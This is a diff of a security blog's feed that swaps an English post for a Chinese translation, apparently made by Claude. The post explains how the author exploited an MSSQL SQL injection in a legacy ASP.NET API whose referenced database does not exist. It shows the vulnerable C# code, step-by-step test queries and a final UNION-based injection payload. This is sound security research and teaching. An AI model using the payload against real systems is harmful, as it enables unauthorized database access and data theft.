@@ -588,15 +588,16 @@ data-copied-label="已複製！"
 &lt;/div&gt;
 &lt;p&gt;不論是 StandardOutput 還是 StandardError 同樣都有 4,096 bytes 的 buffer 限制，如果 StandardError 先塞滿了，child process 就會先卡住，可是我們的主程序還在等它輸出完 StandardOutput 而不會去讀 StandardError，同樣造成了 deadlock。要在最初版本的 WebShell 中複現這個問題也很簡單，只要在指令上把 stdout 重導向到 stderr，也就是 &lt;code&gt;dir C:\windows\system32 1&amp;gt;&amp;amp;2&lt;/code&gt; 就可以讓 WebShell timeout。&lt;/p&gt;
 &lt;p&gt;總結來說，在 C# / .NET 中要使用 &lt;code&gt;System.Diagnostics.Process&lt;/code&gt; 以及 &lt;code&gt;System.Diagnostics.ProcessStartInfo.RedirectStandardOutput = true&lt;/code&gt; 來讀取子程序的 StandardOutput 時，最正確方式是使用 &lt;code&gt;System.Diagnostics.Process.OutputDataReceived&lt;/code&gt; 異步事件來讀取輸出，而處理 StandardError 時也亦同，搭配 WaitForExit 實作 timeout 機制時也必須使用異步讀取。&lt;/p&gt;
-&lt;p&gt;結論，原來我真的不會寫 C# 啊！&lt;/p&gt;</description></item><item><title>No Database No Table, how do you do MSSQL Injection?</title><link>https://cyku.tw/blog/no-database-mssql-injection/</link><pubDate>Sun, 04 Aug 2024 16:05:05 +0800</pubDate><guid>https://cyku.tw/blog/no-database-mssql-injection/</guid><description>
-&lt;p&gt;One day, while reviewing the code of an ASP.NET website, I came across a special case of SQL Injection with Microsoft SQL Server, basically the form of SQL Injection is like this:&lt;/p&gt;
+&lt;p&gt;結論，原來我真的不會寫 C# 啊！&lt;/p&gt;</description></item><item><title>沒有資料庫也沒有資料表，MSSQL Injection 該怎麼打？</title><link>https://cyku.tw/blog/no-database-mssql-injection/</link><pubDate>Sun, 04 Aug 2024 16:05:05 +0800</pubDate><guid>https://cyku.tw/blog/no-database-mssql-injection/</guid><description>
+&lt;p&gt;&lt;em&gt;本文由 Claude 譯自&lt;a href="https://cyku.tw/english/no-database-mssql-injection/"&gt;英文原文&lt;/a&gt;。&lt;/em&gt;&lt;/p&gt;
+&lt;p&gt;有一天在審查某個 ASP.NET 網站的程式碼時，我遇到一個 Microsoft SQL Server 上很特殊的 SQL Injection，它的形式大致如下：&lt;/p&gt;
 &lt;div class="hextra-code-block hx:relative hx:mt-6 hx:first:mt-0 hx:group/code"&gt;
 &lt;div&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"&gt;&lt;code class="language-csharp" data-lang="csharp"&gt;&lt;span style="display:flex;"&gt;&lt;span&gt;&lt;span style="color:#66d9ef"&gt;string&lt;/span&gt; sql = &lt;span style="color:#66d9ef"&gt;string&lt;/span&gt;.Format(
 &lt;/span&gt;&lt;/span&gt;&lt;span style="display:flex;"&gt;&lt;span&gt; &lt;span style="color:#e6db74"&gt;&amp;#34;SELECT ReportsDB..{0}.* &amp;#34;&lt;/span&gt; +
 &lt;/span&gt;&lt;/span&gt;&lt;span style="display:flex;"&gt;&lt;span&gt; &lt;span style="color:#e6db74"&gt;&amp;#34;FROM ReportsDB..{0} &amp;#34;&lt;/span&gt; +
 &lt;/span&gt;&lt;/span&gt;&lt;span style="display:flex;"&gt;&lt;span&gt; &lt;span style="color:#e6db74"&gt;&amp;#34;WHERE ReportsDB..{0}.Id = 1 &amp;#34;&lt;/span&gt;
 &lt;/span&gt;&lt;/span&gt;&lt;span style="display:flex;"&gt;&lt;span&gt;, Request[&lt;span style="color:#e6db74"&gt;&amp;#34;table&amp;#34;&lt;/span&gt;]);
-&lt;/span&gt;&lt;/span&gt;&lt;span style="display:flex;"&gt;&lt;span&gt;&lt;span style="color:#75715e"&gt;// ReportsDB doesn&amp;#39;t exist&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/div&gt;&lt;div class="hextra-code-copy-btn-container hx:opacity-0 hx:transition hx:group-hover/code:opacity-100 hx:flex hx:gap-1 hx:absolute hx:m-[11px] hx:right-0 hx:top-0"&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span style="display:flex;"&gt;&lt;span&gt;&lt;span style="color:#75715e"&gt;// ReportsDB 不存在&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/div&gt;&lt;div class="hextra-code-copy-btn-container hx:opacity-0 hx:transition hx:group-hover/code:opacity-100 hx:flex hx:gap-1 hx:absolute hx:m-[11px] hx:right-0 hx:top-0"&gt;
 &lt;button
 class="hextra-code-copy-btn hx:group/copybtn hx:cursor-pointer hx:transition-all hx:active:opacity-50 hx:bg-primary-700/5 hx:border hx:border-black/5 hx:text-gray-600 hx:hover:text-gray-900 hx:rounded-md hx:p-1.5 hx:dark:bg-primary-300/10 hx:dark:border-white/10 hx:dark:text-gray-400 hx:dark:hover:text-gray-50"
 title="複製程式碼"
@@ -608,7 +609,7 @@ data-copied-label="已複製！"
 &lt;/button&gt;
 &lt;/div&gt;
 &lt;/div&gt;
-&lt;p&gt;The first time I saw it, I thought it was just a simple SQL Injection that I could exploit as usual, I could be wrong. This code was found in a legacy API, there's actually no database called &amp;quot;ReportsDB&amp;quot; in that MSSQL server. If we try to inject stacked query, MSSQL will just respond error and won't execute the second query, because &amp;quot;ReportsDB&amp;quot; dosen't exist.&lt;/p&gt;
+&lt;p&gt;第一眼看到時，我以為這只是個普通的 SQL Injection，照平常的方法打就好，但我錯了。這段程式碼位在一支舊的 API 裡，那台 MSSQL 伺服器上其實根本沒有叫「ReportsDB」的資料庫。如果試著注入 stacked query，MSSQL 只會回傳錯誤，不會執行第二段查詢，因為「ReportsDB」不存在。&lt;/p&gt;
 &lt;div class="hextra-code-block hx:relative hx:mt-6 hx:first:mt-0 hx:group/code"&gt;
 &lt;div&gt;&lt;pre&gt;&lt;code&gt;1&amp;gt; select ReportsDB..foobar; waitfor delay &amp;#39;00:00:03&amp;#39;; -- .*
 2&amp;gt; go
@@ -625,7 +626,7 @@ data-copied-label="已複製！"
 &lt;/button&gt;
 &lt;/div&gt;
 &lt;/div&gt;
-&lt;p&gt;Then I tried to use subquery to create a table called &amp;quot;ReportsDB&amp;quot; but got error again.&lt;/p&gt;
+&lt;p&gt;接著我試著用子查詢建立一個叫「ReportsDB」的資料表，結果還是錯誤。&lt;/p&gt;
 &lt;div class="hextra-code-block hx:relative hx:mt-6 hx:first:mt-0 hx:group/code"&gt;
 &lt;div&gt;&lt;pre&gt;&lt;code&gt;1&amp;gt; select ReportsDB..foobar from (select 1 as foobar) as ReportsDB;
 2&amp;gt; go
@@ -642,7 +643,7 @@ data-copied-label="已複製！"
 &lt;/button&gt;
 &lt;/div&gt;
 &lt;/div&gt;
-&lt;p&gt;&amp;quot;Invalid column name&amp;quot; is an interesting result, it means that MSSQL considers &amp;quot;ReportsDB..foobar&amp;quot; to be &lt;code&gt;&amp;lt;table_name&amp;gt;.&amp;lt;column_name&amp;gt;.&amp;lt;something&amp;gt;&lt;/code&gt; instead of &lt;code&gt;&amp;lt;database_name&amp;gt;.&amp;lt;schema_name&amp;gt;.&amp;lt;column_name&amp;gt;&lt;/code&gt;. The database_name is ReportsDB and column_name is an empty string now, the next question which I was thinking is that &amp;quot;Can I define a column_name with empty string using AS statement?&amp;quot;. The answer is NO.&lt;/p&gt;
+&lt;p&gt;「Invalid column name」是個有趣的結果，代表 MSSQL 把「ReportsDB..foobar」視為 &lt;code&gt;&amp;lt;table_name&amp;gt;.&amp;lt;column_name&amp;gt;.&amp;lt;something&amp;gt;&lt;/code&gt;，而不是 &lt;code&gt;&amp;lt;database_name&amp;gt;.&amp;lt;schema_name&amp;gt;.&amp;lt;column_name&amp;gt;&lt;/code&gt;。現在 database_name 是 ReportsDB，column_name 則是空字串。我接著想的問題是：「能不能用 AS 定義一個名稱為空字串的欄位？」答案是不行。&lt;/p&gt;
 &lt;div class="hextra-code-block hx:relative hx:mt-6 hx:first:mt-0 hx:group/code"&gt;
 &lt;div&gt;&lt;pre&gt;&lt;code&gt;1&amp;gt; select ReportsDB..foobar from (select 1 as &amp;#39;&amp;#39;) as ReportsDB;
 2&amp;gt; go
@@ -663,7 +664,7 @@ data-copied-label="已複製！"
 &lt;/button&gt;
 &lt;/div&gt;
 &lt;/div&gt;
-&lt;p&gt;I also tried to create a column called &amp;quot;.foobar&amp;quot;, which is a valid column name, but MSSQL never considers that the second dot of &amp;quot;ReportsDB..foobar&amp;quot; is the part of the column name.&lt;/p&gt;
+&lt;p&gt;我也試過建立一個叫「.foobar」的欄位，這是合法的欄位名稱，但 MSSQL 從來不會把「ReportsDB..foobar」的第二個點當成欄位名稱的一部分。&lt;/p&gt;
 &lt;div class="hextra-code-block hx:relative hx:mt-6 hx:first:mt-0 hx:group/code"&gt;
 &lt;div&gt;&lt;pre&gt;&lt;code&gt;1&amp;gt; select ReportsDB..foobar from (select 1 as [.foobar]) as ReportsDB;
 2&amp;gt; go
@@ -680,9 +681,9 @@ data-copied-label="已複製！"
 &lt;/button&gt;
 &lt;/div&gt;
 &lt;/div&gt;
-&lt;p&gt;It seems to end, but it can't be, can it?&lt;/p&gt;
-&lt;p&gt;&lt;strong&gt;Space Trimming to the Rescue&lt;/strong&gt;&lt;/p&gt;
-&lt;p&gt;In MSSQL, trailing whitespace is valid when defining column names, and it does work if the statement of SELECT uses a column name that contains trailing whitespace.&lt;/p&gt;
+&lt;p&gt;看起來到此為止了，但不可能就這樣結束吧？&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;靠修剪空白解圍&lt;/strong&gt;&lt;/p&gt;
+&lt;p&gt;在 MSSQL 裡，定義欄位名稱時結尾帶空白是合法的；SELECT 敘述使用含結尾空白的欄位名稱時，也確實可以正常運作。&lt;/p&gt;
 &lt;div class="hextra-code-block hx:relative hx:mt-6 hx:first:mt-0 hx:group/code"&gt;
 &lt;div&gt;&lt;pre&gt;&lt;code&gt;1&amp;gt; select [ReportsDB].[a ] from (select 1 as [a ]) as ReportsDB;
 2&amp;gt; go
@@ -701,7 +702,7 @@ data-copied-label="已複製！"
 &lt;/button&gt;
 &lt;/div&gt;
 &lt;/div&gt;
-&lt;p&gt;But what if without whitespace in the first SELECT? It still works ..&lt;/p&gt;
+&lt;p&gt;但如果外層的 SELECT 不帶空白呢？還是可以……&lt;/p&gt;
 &lt;div class="hextra-code-block hx:relative hx:mt-6 hx:first:mt-0 hx:group/code"&gt;
 &lt;div&gt;&lt;pre&gt;&lt;code&gt;1&amp;gt; select [ReportsDB].[a] from (select 1 as [a ]) as ReportsDB;
 2&amp;gt; go
@@ -720,7 +721,7 @@ data-copied-label="已複製！"
 &lt;/button&gt;
 &lt;/div&gt;
 &lt;/div&gt;
-&lt;p&gt;Even more whitespaces.&lt;/p&gt;
+&lt;p&gt;空白再多一點也行。&lt;/p&gt;
 &lt;div class="hextra-code-block hx:relative hx:mt-6 hx:first:mt-0 hx:group/code"&gt;
 &lt;div&gt;&lt;pre&gt;&lt;code&gt;1&amp;gt; select [ReportsDB].[a ] from (select 1 as [a ]) as ReportsDB;
 2&amp;gt; go
@@ -745,7 +746,7 @@ data-copied-label="已複製！"
 &lt;/button&gt;
 &lt;/div&gt;
 &lt;/div&gt;
-&lt;p&gt;Apparently, MSSQL does some kind of trimming for whitespace when processing column names. So what if you just use a single whitespace as the column name? The answer is &amp;quot;It still works&amp;quot;.&lt;/p&gt;
+&lt;p&gt;顯然 MSSQL 在處理欄位名稱時會對空白做某種修剪。那如果欄位名稱只有一個空白呢？答案是：「還是可以」。&lt;/p&gt;
 &lt;div class="hextra-code-block hx:relative hx:mt-6 hx:first:mt-0 hx:group/code"&gt;
 &lt;div&gt;&lt;pre&gt;&lt;code&gt;1&amp;gt; select [ReportsDB].[ ] from (select 1 as [ ]) as ReportsDB;
 2&amp;gt; go
@@ -763,8 +764,8 @@ data-copied-label="已複製！"
 &lt;/button&gt;
 &lt;/div&gt;
 &lt;/div&gt;
-&lt;p&gt;MSSQL obviously does not allow you to use empty string in the &lt;code&gt;[]&lt;/code&gt; expression in the SELECT statement. But wait a minute, do you remember what the SQL for the injection point looked like?&lt;/p&gt;
-&lt;p&gt;Well..&lt;/p&gt;
+&lt;p&gt;MSSQL 顯然不允許在 SELECT 敘述的 &lt;code&gt;[]&lt;/code&gt; 裡放空字串。不過等一下，還記得注入點的 SQL 長什麼樣子嗎？&lt;/p&gt;
+&lt;p&gt;這個嘛……&lt;/p&gt;
 &lt;div class="hextra-code-block hx:relative hx:mt-6 hx:first:mt-0 hx:group/code"&gt;
 &lt;div&gt;&lt;pre&gt;&lt;code&gt;1&amp;gt; select ReportsDB..foobar from (select 1 as [ ]) as ReportsDB;
 2&amp;gt; go
@@ -781,10 +782,10 @@ data-copied-label="已複製！"
 &lt;/button&gt;
 &lt;/div&gt;
 &lt;/div&gt;
-&lt;p&gt;IT WORKS..&lt;/p&gt;
-&lt;p&gt;MSSQL accepts empty string as column name with &lt;code&gt;..&lt;/code&gt; syntax. What's happening is that MSSQL considers &lt;code&gt;ReportsDB.&lt;/code&gt; (empty string as column name) to be a valid field, &lt;code&gt;1&lt;/code&gt; to be the value of this field, and &lt;code&gt;int&lt;/code&gt; to be the date type of the field. It tried to look for a property named &lt;code&gt;foobar&lt;/code&gt; under int data type but coudn't find it. The column name in the first SELECT is defined as an empty string, the column name in the subquery is defined as a whitespace, and MSSQL does some kind of whitespace trimming to assume that the two column names are the same, so it ends up working.&lt;/p&gt;
-&lt;p&gt;How do we define the property of a data type in SELECT?&lt;/p&gt;
-&lt;p&gt;In fact, we don't need to do this at all, why not just use existing objects in MSSQL? So I randomly chose a data type called &lt;code&gt;geometry&lt;/code&gt; which has a lots of properies such as &lt;code&gt;STY&lt;/code&gt;. In short, I constructed a SQL like the one below, and it worked perfectly!&lt;/p&gt;
+&lt;p&gt;成功了……&lt;/p&gt;
+&lt;p&gt;MSSQL 在 &lt;code&gt;..&lt;/code&gt; 語法中接受空字串作為欄位名稱。實際發生的事情是：MSSQL 把 &lt;code&gt;ReportsDB.&lt;/code&gt;（以空字串為欄位名稱）視為一個有效的欄位，&lt;code&gt;1&lt;/code&gt; 是這個欄位的值，&lt;code&gt;int&lt;/code&gt; 則是它的資料型別。它試著在 int 型別底下找一個叫 &lt;code&gt;foobar&lt;/code&gt; 的屬性，但找不到。外層 SELECT 的欄位名稱是空字串，子查詢裡的欄位名稱是一個空白，MSSQL 做了某種空白修剪，認為兩個欄位名稱相同，所以最後就這樣成立了。&lt;/p&gt;
+&lt;p&gt;那要怎麼在 SELECT 裡定義資料型別的屬性呢？&lt;/p&gt;
+&lt;p&gt;其實完全不需要這麼做，直接用 MSSQL 裡現成的物件就好了。我隨手挑了一個叫 &lt;code&gt;geometry&lt;/code&gt; 的資料型別，它有很多屬性，例如 &lt;code&gt;STY&lt;/code&gt;。簡單來說，我構造出像下面這樣的 SQL，而它完美地運作了！&lt;/p&gt;
 &lt;div class="hextra-code-block hx:relative hx:mt-6 hx:first:mt-0 hx:group/code"&gt;
 &lt;div&gt;&lt;pre&gt;&lt;code&gt;1&amp;gt; select ReportsDB..STY from (select geometry::STGeomFromText(&amp;#39;POINT(0 0)&amp;#39;,0) as [ ]) as ReportsDB;
 2&amp;gt; go
@@ -802,7 +803,7 @@ data-copied-label="已複製！"
 &lt;/button&gt;
 &lt;/div&gt;
 &lt;/div&gt;
-&lt;p&gt;Finally, I managed to exploit this SQL Injection with a payload similar to the one below. What's even better is that it's UNION based.&lt;/p&gt;
+&lt;p&gt;最後，我用類似下面的 payload 成功利用了這個 SQL Injection。更棒的是，它還是 UNION based 的。&lt;/p&gt;
 &lt;div class="hextra-code-block hx:relative hx:mt-6 hx:first:mt-0 hx:group/code"&gt;
 &lt;div&gt;&lt;pre&gt;&lt;code&gt;?table=STY as id, @@version as data from (select geometry::STGeomFromText(&amp;#39;POINT(0 0)&amp;#39;,0) as [ ]) as ReportsDB -- &lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;div class="hextra-code-copy-btn-container hx:opacity-0 hx:transition hx:group-hover/code:opacity-100 hx:flex hx:gap-1 hx:absolute hx:m-[11px] hx:right-0 hx:top-0"&gt;
 &lt;button
@@ -816,7 +817,7 @@ data-copied-label="已複製！"
 &lt;/button&gt;
 &lt;/div&gt;
 &lt;/div&gt;
-&lt;p&gt;That's the short story I came across. MSSQL's T-SQL is very powerful, and there are probably more simple ways to exploit it, so it's always worth a try.&lt;/p&gt;</description></item><item><title>HITCON 2023 x DEVCORE Wargame: My todolist Write-up</title><link>https://cyku.tw/blog/hitcon-2023-devocre-wargame-mytodolist/</link><pubDate>Mon, 18 Sep 2023 18:16:37 +0800</pubDate><guid>https://cyku.tw/blog/hitcon-2023-devocre-wargame-mytodolist/</guid><description>
+&lt;p&gt;以上就是我遇到的小故事。MSSQL 的 T-SQL 非常強大，大概還有更多更簡單的利用方式，所以永遠值得一試。&lt;/p&gt;</description></item><item><title>HITCON 2023 x DEVCORE Wargame: My todolist Write-up</title><link>https://cyku.tw/blog/hitcon-2023-devocre-wargame-mytodolist/</link><pubDate>Mon, 18 Sep 2023 18:16:37 +0800</pubDate><guid>https://cyku.tw/blog/hitcon-2023-devocre-wargame-mytodolist/</guid><description>
 &lt;p&gt;為了 HITCON 2023 活動，我今年也在企業攤位上準備了三題趣味性質的 Wargame 題目讓參賽者在聽完議程的空閒之餘可以享受一下親自動手解題的快樂，而除了我所準備的題目以外，包括其他所有題目都可以在以下的 GitHub repository 裡找到：&lt;a href="https://github.com/DEVCORE-Wargame/HITCON-2023"target="_blank" rel="noopener"&gt;https://github.com/DEVCORE-Wargame/HITCON-2023&lt;/a&gt;。&lt;/p&gt;
 &lt;p&gt;這次準備的題目分別是 What's my IP、Submit flag 和 My todolist。第一個題目 What's my IP 只要看程式碼就會知道是個 HTTP header 偽造 IP 加上 SQL Injectin 利用的簡單題，只是活動期間參賽者們得憑著經驗與駭客直覺以黑箱方式找出弱點的存在。第二個題目 Submit flag 就是一個經典的 Race Condition，是一個老梗但也是滲透測試中經常被忽略的細節，為了提高成功率從而避免讓參加者浪費太多時間，我特地在中間插入不必要的 sleep，雖然可能讓題目變得過於簡單，希望至少能提醒大家回想起還存在這種弱點就太好了。&lt;/p&gt;
 &lt;p&gt;最後一個題目也是本篇文章想要和大家分享的主題：My todolist。從結論而言，這是一個簡單的 Json.NET 反序列化漏洞的白箱題目，存在漏洞的位置是在程式碼 &lt;a href="https://github.com/DEVCORE-Wargame/HITCON-2023/blob/main/challenges/web/My%20todolist/MyTodolist/MyTodolist/Extensions/WebExtension.cs#L20"target="_blank" rel="noopener"&gt;Extensions/WebExtension.cs&lt;/a&gt; 的第 20 行，但我想稍微和大家分享題目的由來。&lt;/p&gt;
